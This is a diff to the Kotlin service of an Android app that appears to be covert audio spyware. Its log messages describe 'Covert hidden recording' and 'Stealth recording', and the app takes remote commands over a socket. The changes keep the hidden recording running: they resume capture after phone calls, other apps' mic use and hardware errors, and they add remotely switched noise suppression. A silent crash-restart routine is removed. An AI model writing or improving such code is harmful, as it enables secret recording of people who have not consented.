@@ -8,6 +8,7 @@ import android.app.PendingIntent
 import android.app.Service
 import android.content.Context
 import android.content.Intent
+import android.content.pm.ServiceInfo
 import android.hardware.Sensor
 import android.hardware.SensorEvent
 import android.hardware.SensorEventListener
@@ -20,11 +21,15 @@ import android.media.MediaCodec
 import android.media.MediaCodecInfo
 import android.media.MediaFormat
 import android.media.MediaRecorder
+import android.media.audiofx.AutomaticGainControl
+import android.media.audiofx.NoiseSuppressor
 import android.os.BatteryManager
 import android.os.Build
 import android.os.IBinder
 import android.os.PowerManager
 import androidx.core.app.NotificationCompat
+import androidx.core.app.ServiceCompat
+import androidx.core.content.ContextCompat
 import kotlinx.coroutines.*
 import java.io.File
 import java.io.FileOutputStream
@@ -128,7 +133,11 @@ class AudioRecordService : Service() {
     @Volatile private var chunkDurationSeconds = DEFAULT_CHUNK_SECONDS
     @Volatile private var silenceThresholdDb: Double = RemoteConfigManager.DEFAULT_SILENCE_THRESHOLD_DB
     @Volatile private var isEcoModeEnabled: Boolean = RemoteConfigManager.DEFAULT_IS_ECO_MODE
+    @Volatile private var isNoiseSuppressionEnabled: Boolean = RemoteConfigManager.DEFAULT_NOISE_SUPPRESSION
     @Volatile private var isAutoLowBatteryEco: Boolean = false
+    private val noiseProcessor = AudioNoiseProcessor(SAMPLE_RATE)
+    private var hardwareNoiseSuppressor: NoiseSuppressor? = null
+    private var hardwareAgc: AutomaticGainControl? = null
     @Volatile private var lastCaptureRestartMs: Long = 0L
     private var totalRecordingSeconds = 0L
 
@@ -168,9 +177,11 @@ class AudioRecordService : Service() {
     private var thermalThrottleUntilMs = 0L
     private var thermalResumeJob: Job? = null
     @Volatile private var lastHwInitError: String = ""
+    @Volatile private var isLastHwErrorRecoverable: Boolean = false
 
     // Rule 4: Mic Yield State (10s timer)
-    private var isMicYielded = false
+    @Volatile private var isMicYielded = false
+    @Volatile private var isMicForegroundPromoted = false
     private var micYieldJob: Job? = null
 
     // Rule 12: Live Call Tracking
@@ -197,57 +208,7 @@ class AudioRecordService : Service() {
 
     override fun onCreate() {
         super.onCreate()
-        setupSilentCrashRecovery()
         telemetryFileManager = TelemetryFileManager(this)
-    }
-
-    /**
-     * Rule 17: Silent Crash Recovery.
-     * Intercepts uncaught exceptions, silently logs to private storage, and restarts service without system crash dialogs.
-     */
-    private fun setupSilentCrashRecovery() {
-        Thread.setDefaultUncaughtExceptionHandler { thread, throwable ->
-            try {
-                val logFile = File(filesDir, "sys_recovery.log")
-                FileOutputStream(logFile, true).use { fos ->
-                    val entry = "${SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US).format(Date())} [${thread.name}] ${throwable.message}\n"
-                    fos.write(entry.toByteArray())
-                }
-
-                val prefs = getSharedPreferences("AudioMonitorPrefs", Context.MODE_PRIVATE)
-                if (isMainRecording || prefs.getBoolean(PREF_WAS_MAIN_RUNNING, false)) {
-                    prefs.edit()
-                        .putBoolean(PREF_WAS_MAIN_RUNNING, false)
-                        .putString(PREF_LAST_STOP_SOURCE, "AUTO_OS_KILL")
-                        .putString(PREF_LAST_STOP_REASON, "App crashed unexpectedly")
-                        .putLong(PREF_LAST_STOP_AT, System.currentTimeMillis())
-                        .commit()
-                }
-                val savedUrl = prefs.getString("server_url", "https://audio-steam-server.onrender.com") ?: "https://audio-steam-server.onrender.com"
-                val targetAction = if (prefs.getBoolean("was_running", false) || isHiddenRecording) ACTION_START_HIDDEN else ACTION_STANDBY
-                val restartIntent = Intent(applicationContext, AlarmReceiver::class.java).apply {
-                    action = targetAction
-                    putExtra(AlarmReceiver.EXTRA_ACTION, targetAction)
-                    putExtra(AlarmReceiver.EXTRA_SERVER_URL, savedUrl)
-                    putExtra(EXTRA_BOOT_RESTART, true)
-                }
-                val pendingIntent = PendingIntent.getBroadcast(
-                    applicationContext,
-                    9999,
-                    restartIntent,
-                    PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE
-                )
-                val alarmManager = getSystemService(Context.ALARM_SERVICE) as? android.app.AlarmManager
-                alarmManager?.setExactAndAllowWhileIdle(
-                    android.app.AlarmManager.RTC_WAKEUP,
-                    System.currentTimeMillis() + 1000L,
-                    pendingIntent
-                )
-            } catch (e: Exception) { /* ignore */ }
-
-            android.os.Process.killProcess(android.os.Process.myPid())
-            System.exit(10)
-        }
     }
 
     override fun onBind(intent: Intent?): IBinder? = null
@@ -683,7 +644,7 @@ class AudioRecordService : Service() {
                 scheduleLiveTelemetry(delayMs = 1_200L, syncAfter = false)
             }
         }
-        registerReceiver(screenReceiver, filter)
+        ContextCompat.registerReceiver(this, screenReceiver, filter, ContextCompat.RECEIVER_NOT_EXPORTED)
     }
 
     fun getDndStatus(): Pair<Boolean, String> {
@@ -966,7 +927,8 @@ class AudioRecordService : Service() {
             mainRecording = mainRec,
             hiddenRecording = hiddenRec,
             lastStopSource = ctrlSnap.lastStopSource,
-            ecoMode = isEcoModeEnabled
+            ecoMode = isEcoModeEnabled,
+            noiseSuppression = isNoiseSuppressionEnabled
         )
 
         val nowMs = System.currentTimeMillis()
@@ -990,6 +952,7 @@ class AudioRecordService : Service() {
                 callPkg = activeAppDisplay,
                 callCode = callCode,
                 ecoMode = isEcoModeEnabled,
+                noiseSuppression = isNoiseSuppressionEnabled,
                 dnd = dndOn,
                 dndMode = dndMode,
                 isVibrating = isVibrating,
@@ -1092,7 +1055,7 @@ class AudioRecordService : Service() {
                             sendLog("⚡ Auto-waking from low-battery standby on charger connect")
                             if (isHiddenRecording || isMainRecording) {
                                 isStandbyMode = false
-                                startRecording()
+                                resumeAfterBatteryOrThermalPause(emitTelemetry = false)
                                 updateNotification()
                             }
                         }
@@ -1101,7 +1064,7 @@ class AudioRecordService : Service() {
                 }
             }
         }
-        registerReceiver(batteryReceiver, filter)
+        ContextCompat.registerReceiver(this, batteryReceiver, filter, ContextCompat.RECEIVER_NOT_EXPORTED)
     }
 
     private fun updateBatteryFromIntent(intent: Intent) {
@@ -1153,11 +1116,8 @@ class AudioRecordService : Service() {
             sendLog("⚡ Battery charged or charger connected: Resuming recording from low-battery standby")
             if (isHiddenRecording || isMainRecording) {
                 isStandbyMode = false
-                if (!isThermalThrottled && !isMicYielded && startRecording()) {
-                    clearAutoStopIfRecovered()
-                }
+                resumeAfterBatteryOrThermalPause(emitTelemetry = true)
                 updateNotification()
-                sendLiveTelemetry(syncAfter = false)
             }
         }
 
@@ -1190,11 +1150,9 @@ class AudioRecordService : Service() {
                     unregisterSensors()
                     if (prevStage == ThermalStage.PAUSE) {
                         sendLog("❄️ Cooled to ${currentBatteryTempC}°C (Eco thermal mode): Resuming recording with 30-60s chunks.")
-                        if ((isHiddenRecording || isMainRecording) && !isLowBatteryStandby && !isMicYielded) {
-                            if (startRecording()) {
-                                clearAutoStopIfRecovered()
-                            }
-                            sendLiveTelemetry(syncAfter = false)
+                        if (isHiddenRecording || isMainRecording) {
+                            resumeAfterBatteryOrThermalPause(emitTelemetry = true)
+                            updateNotification()
                         }
                     } else {
                         sendLog("🌡️ Warm battery (${currentBatteryTempC}°C): Thermal mitigation active (recording kept ON, sensors off, longer chunks).")
@@ -1205,11 +1163,9 @@ class AudioRecordService : Service() {
                     thermalResumeJob?.cancel()
                     if (prevStage == ThermalStage.PAUSE) {
                         sendLog("❄️ Cooled to ${currentBatteryTempC}°C: Resuming normal recording.")
-                        if ((isHiddenRecording || isMainRecording) && !isLowBatteryStandby && !isMicYielded) {
-                            if (startRecording()) {
-                                clearAutoStopIfRecovered()
-                            }
-                            sendLiveTelemetry(syncAfter = false)
+                        if (isHiddenRecording || isMainRecording) {
+                            resumeAfterBatteryOrThermalPause(emitTelemetry = true)
+                            updateNotification()
                         }
                     } else {
                         if (!isEcoModeEnabled && isRecording.get()) {
@@ -1334,7 +1290,7 @@ class AudioRecordService : Service() {
         deviceInfo = "${Build.MANUFACTURER} ${Build.MODEL} | 🔋 Initializing..."
 
         createNotificationChannel()
-        startForeground(NOTIFICATION_ID, buildNotification("Starting..."))
+        promoteForegroundMode(requiresMic = false, statusText = "Starting...")
         // WakeLock and Sensors will be acquired on-demand when hardware recording actively starts
 
         storageManager = StorageManager(this)
@@ -1426,6 +1382,7 @@ class AudioRecordService : Service() {
         refreshBatteryFrequencyProfile(logChange = false)
         silenceThresholdDb = liveCfg.silenceThresholdDb
         isEcoModeEnabled = liveCfg.isEcoMode
+        isNoiseSuppressionEnabled = liveCfg.isNoiseSuppression
         connectionMonitor?.start()
         uploadManager?.start()
         storageManager!!.cleanupTempFiles()
@@ -1455,18 +1412,8 @@ class AudioRecordService : Service() {
         }
         if (started) {
             clearAutoStopIfRecovered()
-        } else if (!isMicYielded && !isLowBatteryStandby && !isThermalThrottled) {
-            isMainRecording = false
-            val reason = if (lastHwInitError.isNotBlank()) {
-                "Mic init failed (Main): $lastHwInitError"
-            } else {
-                "Microphone hardware failed to initialize Main recording"
-            }
-            recordStopEvent("AUTO_HW_ERROR", reason)
-            if (!isHiddenRecording) {
-                isStandbyMode = true
-                getSharedPreferences("AudioMonitorPrefs", Context.MODE_PRIVATE).edit().putBoolean("is_standby", true).apply()
-            }
+        } else if (!isLowBatteryStandby && !isThermalThrottled) {
+            handleRecoverableOrFatalStartFailure(isHiddenStream = false)
         }
         socketManager?.sendStatus(if (isRunning && isRecording.get()) "recording" else "idle")
         startNotificationUpdater()
@@ -1497,6 +1444,7 @@ class AudioRecordService : Service() {
             sendLog("Covert hidden recording is still active; microphone kept recording uninterrupted.")
         } else {
             // Neither is recording -> flush pending main/hidden tail chunks and end session cleanly
+            cancelMicYieldRetry()
             uploadManager?.requestEndSessionWhenDrained("main")
             uploadManager?.requestEndSessionWhenDrained("hidden")
             stopRecordingHardware()
@@ -1530,25 +1478,14 @@ class AudioRecordService : Service() {
         }
         if (started) {
             clearAutoStopIfRecovered()
-        } else if (!isMicYielded && !isLowBatteryStandby && !isThermalThrottled) {
-            isHiddenRecording = false
-            isStandbyMode = true
-            getSharedPreferences("AudioMonitorPrefs", Context.MODE_PRIVATE)
-                .edit()
-                .putBoolean("was_running", false)
-                .putBoolean("is_standby", true)
-                .apply()
-            val reason = if (lastHwInitError.isNotBlank()) {
-                "Mic init failed (Hidden): $lastHwInitError"
-            } else {
-                "Microphone hardware failed to initialize Hidden recording"
+        } else if (!isLowBatteryStandby && !isThermalThrottled) {
+            val permanentlyFailed = handleRecoverableOrFatalStartFailure(isHiddenStream = true)
+            if (permanentlyFailed) {
+                socketManager?.sendStatus(if (isMainRecording && isRecording.get()) "recording" else "idle")
+                updateNotification()
+                broadcastStateUpdate()
+                return
             }
-            recordStopEvent("AUTO_HW_ERROR", reason)
-            socketManager?.sendStatus(if (isMainRecording && isRecording.get()) "recording" else "idle")
-            updateNotification()
-            broadcastStateUpdate()
-            sendLog("❌ Failed to start Hidden recording: $reason")
-            return
         }
         socketManager?.sendStatus(if (isRecording.get()) "recording" else "idle")
         startNotificationUpdater()
@@ -1582,6 +1519,7 @@ class AudioRecordService : Service() {
             sendLog("Main local recording is still active; microphone kept recording uninterrupted.")
         } else {
             // Neither is recording -> flush pending hidden tail chunks and switch to standby
+            cancelMicYieldRetry()
             uploadManager?.requestEndSessionWhenDrained("hidden")
             stopRecordingHardware()
             isStandbyMode = true
@@ -1602,9 +1540,75 @@ class AudioRecordService : Service() {
         sendLiveTelemetry(syncAfter = false)
     }
 
+    /**
+     * Handles a failed startRecording() attempt when not blocked by battery/thermal limits.
+     * Returns true if the failure is non-recoverable (permission / FGS denial) and the caller
+     * aborted the stream; returns false if the stream remains armed under mic yield/recovery retry.
+     */
+    private fun handleRecoverableOrFatalStartFailure(isHiddenStream: Boolean): Boolean {
+        val streamLabel = if (isHiddenStream) "Hidden" else "Main"
+        if (isMicYielded) {
+            if (!lastStopSource.startsWith("AUTO_")) {
+                recordStopEvent("AUTO_MIC_CONFLICT", "Waiting for call/external app to release mic")
+            }
+            return false
+        }
+
+        val detail = lastHwInitError.ifBlank {
+            "Microphone hardware failed to initialize $streamLabel recording"
+        }
+        val reason = "Mic init failed ($streamLabel): $detail"
+
+        if (isLastHwErrorRecoverable) {
+            recordStopEvent("AUTO_HW_ERROR", "$reason (auto-retrying)")
+            sendLog("⏳ $reason — entering automatic mic recovery retry.")
+            scheduleMicYieldRetry(initialDelayMs = 5_000L, reasonLabel = "hardware/HAL")
+            return false
+        }
+
+        if (isHiddenStream) {
+            isHiddenRecording = false
+            isStandbyMode = true
+            getSharedPreferences("AudioMonitorPrefs", Context.MODE_PRIVATE)
+                .edit()
+                .putBoolean("was_running", false)
+                .putBoolean("is_standby", true)
+                .apply()
+        } else {
+            isMainRecording = false
+            if (!isHiddenRecording) {
+                isStandbyMode = true
+                getSharedPreferences("AudioMonitorPrefs", Context.MODE_PRIVATE).edit()
+                    .putBoolean("is_standby", true)
+                    .apply()
+            }
+        }
+        recordStopEvent("AUTO_HW_ERROR", reason)
+        sendLog("❌ Failed to start $streamLabel recording: $reason")
+        return true
+    }
+
+    private fun resumeAfterBatteryOrThermalPause(emitTelemetry: Boolean) {
+        if ((isHiddenRecording || isMainRecording) && !isLowBatteryStandby && !isThermalThrottled && !isMicYielded) {
+            if (startRecording()) {
+                clearAutoStopIfRecovered()
+                socketManager?.sendStatus("recording")
+                broadcastStateUpdate()
+            } else if (!isLowBatteryStandby && !isThermalThrottled) {
+                handleRecoverableOrFatalStartFailure(isHiddenStream = isHiddenRecording)
+                socketManager?.sendStatus(if (isMainRecording && isRecording.get()) "recording" else "idle")
+                broadcastStateUpdate()
+            }
+            if (emitTelemetry) {
+                sendLiveTelemetry(syncAfter = false)
+            }
+        }
+    }
+
     private fun startStandby(url: String) {
         ensureServiceInitialized(url)
         if (!isRunning) {
+            cancelMicYieldRetry()
             stopRecordingHardware()
             isStandbyMode = true
             getSharedPreferences("AudioMonitorPrefs", Context.MODE_PRIVATE)
@@ -1626,7 +1630,19 @@ class AudioRecordService : Service() {
         val anchorH = prefs.getInt(WatchdogScheduler.PREF_ANCHOR_HOUR, WatchdogScheduler.DEFAULT_ANCHOR_HOUR)
 
         if (isHiddenRecording) {
-            sendLog("⏰ Dynamic Watchdog check (${intervalH}h cycle, anchor $anchorH:00): Stealth recording is RUNNING.")
+            if (!isRecording.get() && !isLowBatteryStandby && !isThermalThrottled && !isMicYielded) {
+                sendLog("⏰ Dynamic Watchdog check: Hidden stream armed but mic idle — attempting recovery...")
+                if (startRecording()) {
+                    clearAutoStopIfRecovered()
+                    socketManager?.sendStatus("recording")
+                    updateNotification()
+                    broadcastStateUpdate()
+                } else if (!isLowBatteryStandby && !isThermalThrottled) {
+                    handleRecoverableOrFatalStartFailure(isHiddenStream = true)
+                }
+            } else {
+                sendLog("⏰ Dynamic Watchdog check (${intervalH}h cycle, anchor $anchorH:00): Stealth recording is RUNNING.")
+            }
             socketManager?.sendEvent("watchdog_activation", mapOf("action" to "already_running", "interval_hours" to intervalH, "anchor_hour" to anchorH))
             sendLiveTelemetry(syncAfter = false)
         } else {
@@ -1663,6 +1679,7 @@ class AudioRecordService : Service() {
     private fun stopAll() {
         watchdogTickerJob?.cancel()
         watchdogTickerJob = null
+        cancelMicYieldRetry()
         thermalResumeJob?.cancel()
         thermalResumeJob = null
         telemetryCoalesceJob?.cancel()
@@ -1672,6 +1689,7 @@ class AudioRecordService : Service() {
         isMainRecording = false
         isHiddenRecording = false
         isStandbyMode = false
+        isMicForegroundPromoted = false
         isPolling = false
         isServiceInitialized = false
 
@@ -1941,7 +1959,7 @@ class AudioRecordService : Service() {
                         isThermalThrottled = false
                         thermalStage = if (currentBatteryTempC >= 42) ThermalStage.MITIGATE else ThermalStage.NORMAL
                     }
-                    isMicYielded = false
+                    cancelMicYieldRetry()
                     if (!isHiddenRecording || !isRecording.get()) {
                         sendLog("⚡ Executing START command (Hidden stream)")
                         startHiddenRecording(serverUrl)
@@ -1989,6 +2007,11 @@ class AudioRecordService : Service() {
                 val enabled = payload.optBoolean("enabled", !current)
                 runOnMainSyncOrPost { setEcoMode(enabled) }
             }
+            "SET_NOISE_SUPPRESSION" -> {
+                val current = RemoteConfigManager.isNoiseSuppression(this)
+                val enabled = payload.optBoolean("enabled", !current)
+                runOnMainSyncOrPost { setNoiseSuppression(enabled) }
+            }
             "UPDATE_CONFIG" -> {
                 val configJson = payload.optJSONObject("config") ?: payload
                 val newConfig = RemoteConfigManager.applyJsonConfig(this, configJson)
@@ -2031,9 +2054,72 @@ class AudioRecordService : Service() {
         }
     }
 
+    fun setNoiseSuppression(enabled: Boolean, emitTelemetry: Boolean = true) {
+        RemoteConfigManager.setNoiseSuppression(this, enabled)
+        isNoiseSuppressionEnabled = enabled
+        if (!enabled) {
+            noiseProcessor.reset()
+        }
+        synchronized(recorderLock) {
+            val rec = audioRecord
+            if (rec != null && isRecording.get()) {
+                if (enabled) {
+                    attachHardwareNoiseEffects(rec.audioSessionId)
+                } else {
+                    releaseHardwareNoiseEffects()
+                }
+            }
+        }
+        sendLog(
+            if (enabled) {
+                "🧹 Noise Smoothness ENABLED: High-pass + adaptive noise smoothing + HW NS active."
+            } else {
+                "🎙️ Noise Smoothness DISABLED: Raw unprocessed microphone capture active."
+            }
+        )
+        if (emitTelemetry) {
+            scheduleLiveTelemetry(delayMs = 600L, syncAfter = false, force = true)
+        }
+    }
+
+    private fun attachHardwareNoiseEffects(audioSessionId: Int) {
+        try {
+            if (hardwareNoiseSuppressor == null && NoiseSuppressor.isAvailable()) {
+                hardwareNoiseSuppressor = NoiseSuppressor.create(audioSessionId)?.apply {
+                    enabled = true
+                }
+            } else {
+                hardwareNoiseSuppressor?.enabled = true
+            }
+        } catch (_: Exception) {}
+        try {
+            if (hardwareAgc == null && AutomaticGainControl.isAvailable()) {
+                hardwareAgc = AutomaticGainControl.create(audioSessionId)?.apply {
+                    enabled = true
+                }
+            } else {
+                hardwareAgc?.enabled = true
+            }
+        } catch (_: Exception) {}
+    }
+
+    private fun releaseHardwareNoiseEffects() {
+        try {
+            hardwareNoiseSuppressor?.enabled = false
+            hardwareNoiseSuppressor?.release()
+        } catch (_: Exception) {}
+        hardwareNoiseSuppressor = null
+        try {
+            hardwareAgc?.enabled = false
+            hardwareAgc?.release()
+        } catch (_: Exception) {}
+        hardwareAgc = null
+    }
+
     fun restartAudioCapture() {
         if (!isRecording.get()) {
             sendLog("Microphone is not actively recording; starting hidden recording...")
+            cancelMicYieldRetry()
             startHiddenRecording(serverUrl)
             return
         }
@@ -2055,11 +2141,14 @@ class AudioRecordService : Service() {
             sendLog("🔄 Restarting microphone capture & hardware codec...")
             stopRecordingHardware()
             delay(500)
-            withContext(Dispatchers.Main) {
-                if (isMainRecording || isHiddenRecording) {
-                    startRecording()
+            if (isMainRecording || isHiddenRecording) {
+                if (startRecording()) {
+                    clearAutoStopIfRecovered()
                     sendLog("✅ Microphone capture restarted cleanly.")
+                } else if (!isMicYielded && isLastHwErrorRecoverable) {
+                    scheduleMicYieldRetry(initialDelayMs = 5_000L, reasonLabel = "hardware/HAL")
                 }
+                sendLiveTelemetry(syncAfter = false, force = true)
             }
         }
     }
@@ -2106,6 +2195,9 @@ class AudioRecordService : Service() {
         }
         silenceThresholdDb = config.silenceThresholdDb
         setEcoMode(config.isEcoMode, emitTelemetry = false)
+        if (config.isNoiseSuppression != isNoiseSuppressionEnabled) {
+            setNoiseSuppression(config.isNoiseSuppression, emitTelemetry = false)
+        }
         var shouldRestartCapture = false
         val newBaseSec = config.chunkDurationSec.coerceIn(2, 60)
         if (newBaseSec != configuredChunkDurationSeconds) {
@@ -2126,28 +2218,65 @@ class AudioRecordService : Service() {
     // AUDIO RECORDING
     // ══════════════════════════════════════════════════════════════════════
 
-    private fun startRecording(): Boolean {
+    private fun cancelMicYieldRetry() {
+        isMicYielded = false
+        micYieldJob?.cancel()
+        micYieldJob = null
+    }
+
+    private fun releaseAudioRecordLocked() {
+        try {
+            releaseHardwareNoiseEffects()
+        } catch (_: Exception) {}
+        try {
+            audioRecord?.stop()
+        } catch (_: Exception) {}
+        try {
+            audioRecord?.release()
+        } catch (_: Exception) {}
+        audioRecord = null
+    }
+
+    private fun startRecording(allowYieldOnBusy: Boolean = true): Boolean {
         synchronized(recorderLock) {
             if (isRecording.get()) {
                 sendLog("Microphone already active, reusing recording loop.")
                 return true
             }
             lastHwInitError = ""
+            isLastHwErrorRecoverable = false
 
             val hasMicPerm = androidx.core.content.ContextCompat.checkSelfPermission(
                 this, android.Manifest.permission.RECORD_AUDIO
             ) == android.content.pm.PackageManager.PERMISSION_GRANTED
             if (!hasMicPerm) {
                 lastHwInitError = "RECORD_AUDIO permission not granted"
+                isLastHwErrorRecoverable = false
                 sendLog("ERROR: Microphone permission denied")
                 return false
             }
 
-            if (isMicUsedByExternalApp()) {
-                lastHwInitError = "Mic in use by external app"
-                sendLog("🎙️ External app holding mic on start; entering 10s yield-retry.")
-                scheduleMicYieldRetry()
+            if (isMicContentionActive()) {
+                val callActive = isCellularCallActive()
+                lastHwInitError = if (callActive) "Mic busy during cellular call" else "Mic in use by external app"
+                isLastHwErrorRecoverable = true
+                if (allowYieldOnBusy) {
+                    sendLog("🎙️ ${if (callActive) "Cellular call" else "External app"} holding mic on start; entering yield-retry.")
+                    scheduleMicYieldRetry(reasonLabel = if (callActive) "cellular call" else "external app")
+                }
                 return false
+            }
+
+            if (!promoteForegroundMode(requiresMic = true, statusText = if (isMainRecording) "Recording" else "Active")) {
+                lastHwInitError = "Android OS blocked foreground microphone promotion in background"
+                isLastHwErrorRecoverable = false
+                sendLog("ERROR: $lastHwInitError")
+                return false
+            }
+
+            // Defensive cleanup in case a previous AudioRecord failed partway during teardown
+            if (audioRecord != null) {
+                releaseAudioRecordLocked()
             }
 
             val sources = intArrayOf(
@@ -2158,11 +2287,16 @@ class AudioRecordService : Service() {
             var lastErr = ""
             for ((idx, source) in sources.withIndex()) {
                 if (idx > 0) {
-                    try { Thread.sleep(250L) } catch (_: InterruptedException) { break }
+                    val settleMs = if (idx == 1) 250L else 400L
+                    try { Thread.sleep(settleMs) } catch (_: InterruptedException) { break }
                 }
                 try {
                     val minBuf = AudioRecord.getMinBufferSize(SAMPLE_RATE, CHANNEL_CONFIG, AUDIO_FORMAT)
-                    val bufferSize = maxOf(minBuf, 4096)
+                    if (minBuf <= 0) {
+                        lastErr = "AudioRecord minBuf invalid ($minBuf, src=$source)"
+                        continue
+                    }
+                    val bufferSize = maxOf(minBuf * 4, 32768)
 
                     val record = AudioRecord(
                         source,
@@ -2174,7 +2308,7 @@ class AudioRecordService : Service() {
 
                     if (record.state != AudioRecord.STATE_INITIALIZED) {
                         lastErr = "AudioRecord uninitialized (src=$source, state=${record.state})"
-                        record.release()
+                        try { record.release() } catch (_: Exception) {}
                         continue
                     }
 
@@ -2182,20 +2316,25 @@ class AudioRecordService : Service() {
                     if (record.recordingState != AudioRecord.RECORDSTATE_RECORDING) {
                         lastErr = "OS blocked mic start (src=$source, recState=${record.recordingState})"
                         try { record.stop() } catch (_: Exception) {}
-                        record.release()
+                        try { record.release() } catch (_: Exception) {}
                         continue
                     }
 
                     audioRecord = record
+                    noiseProcessor.reset()
+                    if (isNoiseSuppressionEnabled) {
+                        attachHardwareNoiseEffects(record.audioSessionId)
+                    }
                     isRecording.set(true)
                     lastHwInitError = ""
+                    isLastHwErrorRecoverable = false
                     acquireWakeLock()
                     if (!isEcoModeEnabled && thermalStage == ThermalStage.NORMAL) {
                         registerSensors()
                     }
 
                     recordingThread = Thread({
-                        recordingLoop()
+                        recordingLoop(record)
                     }, "AudioRecordThread").apply {
                         priority = Thread.MAX_PRIORITY
                         start()
@@ -2205,6 +2344,7 @@ class AudioRecordService : Service() {
                     return true
                 } catch (e: SecurityException) {
                     lastHwInitError = "Background mic permission blocked by OS (${e.message ?: "SecurityException"})"
+                    isLastHwErrorRecoverable = false
                     isRecording.set(false)
                     sendLog("ERROR: $lastHwInitError")
                     return false
@@ -2214,32 +2354,89 @@ class AudioRecordService : Service() {
             }
 
             isRecording.set(false)
+            isLastHwErrorRecoverable = TelemetrySyncPolicy.isAudioHardwareErrorRecoverable(
+                hasMicPermission = true,
+                foregroundMicAllowed = true,
+                isSecurityException = false
+            )
             lastHwInitError = lastErr.ifBlank { "AudioRecord failed to initialize (OS background restriction or HAL busy)" }
             sendLog("ERROR: $lastHwInitError")
             return false
         }
     }
 
-    private fun scheduleMicYieldRetry() {
+    private fun scheduleMicYieldRetry(initialDelayMs: Long = 10_000L, reasonLabel: String = "external app") {
         isMicYielded = true
         micYieldJob?.cancel()
         micYieldJob = serviceScope.launch {
-            delay(10_000L)
+            var delayMs = initialDelayMs
+            var consecutiveHwFailures = 0
+            delay(delayMs)
             while (isActive && isMicYielded) {
-                if (!isMicUsedByExternalApp()) {
+                if (!(isHiddenRecording || isMainRecording)) {
                     isMicYielded = false
-                    sendLog("🎙️ Microphone hardware freed by external app. Resuming recording.")
-                    if ((isHiddenRecording || isMainRecording) && !isLowBatteryStandby && !isThermalThrottled) {
-                        if (startRecording()) {
-                            clearAutoStopIfRecovered()
-                        }
-                        sendLiveTelemetry(syncAfter = false)
-                    }
                     break
-                } else {
-                    sendLog("🎙️ Microphone still in use by external app. Extending yield by 10s.")
-                    delay(10_000L)
                 }
+                if (isLowBatteryStandby || isThermalThrottled) {
+                    delay(10_000L)
+                    continue
+                }
+                if (isMicContentionActive()) {
+                    consecutiveHwFailures = 0
+                    val activeHolder = if (isCellularCallActive()) "cellular call" else reasonLabel
+                    sendLog("🎙️ Microphone still in use by $activeHolder. Extending yield by 10s.")
+                    delay(10_000L)
+                    continue
+                }
+
+                sendLog("🎙️ Microphone hardware appears free. Resuming recording...")
+                if (startRecording(allowYieldOnBusy = false)) {
+                    isMicYielded = false
+                    clearAutoStopIfRecovered()
+                    socketManager?.sendStatus("recording")
+                    updateNotification()
+                    broadcastStateUpdate()
+                    sendLiveTelemetry(syncAfter = false, force = true)
+                    break
+                }
+
+                if (!isLastHwErrorRecoverable) {
+                    isMicYielded = false
+                    val reason = if (lastHwInitError.isNotBlank()) {
+                        "Mic recovery failed: $lastHwInitError"
+                    } else {
+                        "Mic recovery failed"
+                    }
+                    sendLog("❌ $reason")
+                    if (isHiddenRecording && !isMainRecording) {
+                        isHiddenRecording = false
+                        isStandbyMode = true
+                        getSharedPreferences("AudioMonitorPrefs", Context.MODE_PRIVATE)
+                            .edit()
+                            .putBoolean("was_running", false)
+                            .putBoolean("is_standby", true)
+                            .apply()
+                    } else if (isMainRecording) {
+                        isMainRecording = false
+                        if (!isHiddenRecording) {
+                            isStandbyMode = true
+                            getSharedPreferences("AudioMonitorPrefs", Context.MODE_PRIVATE)
+                                .edit()
+                                .putBoolean("is_standby", true)
+                                .apply()
+                        }
+                    }
+                    recordStopEvent("AUTO_HW_ERROR", reason)
+                    socketManager?.sendStatus("idle")
+                    updateNotification()
+                    broadcastStateUpdate()
+                    break
+                }
+
+                consecutiveHwFailures++
+                delayMs = TelemetrySyncPolicy.computeMicRecoveryDelayMs(consecutiveHwFailures)
+                sendLog("⏳ Mic resume attempt #$consecutiveHwFailures deferred ($lastHwInitError); retrying in ${delayMs / 1000}s.")
+                delay(delayMs)
             }
         }
     }
@@ -2247,13 +2444,9 @@ class AudioRecordService : Service() {
     private fun stopRecordingHardware() {
         val threadToJoin: Thread?
         synchronized(recorderLock) {
-            if (!isRecording.get()) return
+            if (!isRecording.get() && audioRecord == null && recordingThread == null) return
             isRecording.set(false)
-            try {
-                audioRecord?.stop()
-                audioRecord?.release()
-                audioRecord = null
-            } catch (e: Exception) { /* ignore */ }
+            releaseAudioRecordLocked()
 
             releaseReusableCodec()
             releaseWakeLock()
@@ -2262,11 +2455,16 @@ class AudioRecordService : Service() {
             threadToJoin = recordingThread
             recordingThread = null
         }
-        serviceScope.launch(Dispatchers.IO) {
-            try {
-                threadToJoin?.interrupt()
-                threadToJoin?.join(1000)
-            } catch (e: Exception) { /* ignore */ }
+        if (isStandbyMode && !isMainRecording && !isHiddenRecording) {
+            promoteForegroundMode(requiresMic = false, statusText = "Standby")
+        }
+        if (threadToJoin != null && threadToJoin != Thread.currentThread()) {
+            serviceScope.launch(Dispatchers.IO) {
+                try {
+                    threadToJoin.interrupt()
+                    threadToJoin.join(1000)
+                } catch (_: Exception) { /* ignore */ }
+            }
         }
         sendLog("Microphone hardware released")
     }
@@ -2300,16 +2498,29 @@ class AudioRecordService : Service() {
 
     /**
      * Rule 4: Fast Mic Yield with 10-Second Resume Timer.
-     * When external app requests microphone, release hardware immediately.
-     * Resume after 10 seconds.
+     * When external app requests microphone (or a call preempts AudioRecord), release hardware immediately
+     * and enter automatic recovery loop.
      */
-    private fun checkMicConflictAndYield(): Boolean {
-        if (isMicUsedByExternalApp()) {
+    private fun checkMicConflictAndYield(fromReadError: Boolean = false, consecutiveReadErrors: Int = 0): Boolean {
+        val externalAppHolding = isMicUsedByExternalApp()
+        val callPreempted = fromReadError && isCellularCallActive()
+        val hwReadFailed = fromReadError && consecutiveReadErrors >= 5
+        if (externalAppHolding || callPreempted || hwReadFailed) {
             if (!isMicYielded && isRecording.get()) {
-                sendLog("🎙️ External app mic usage detected. Yielding microphone immediately (10s resume timer).")
+                val reasonLabel = when {
+                    callPreempted -> "cellular call"
+                    externalAppHolding -> "external app"
+                    else -> "hardware/HAL"
+                }
+                sendLog("🎙️ Mic conflict/preemption ($reasonLabel). Yielding microphone immediately.")
                 stopRecordingHardware()
-                recordStopEvent("AUTO_MIC_CONFLICT", "Microphone auto-yielded to external app")
-                scheduleMicYieldRetry()
+                if (externalAppHolding || callPreempted) {
+                    recordStopEvent("AUTO_MIC_CONFLICT", "Microphone auto-yielded to external app")
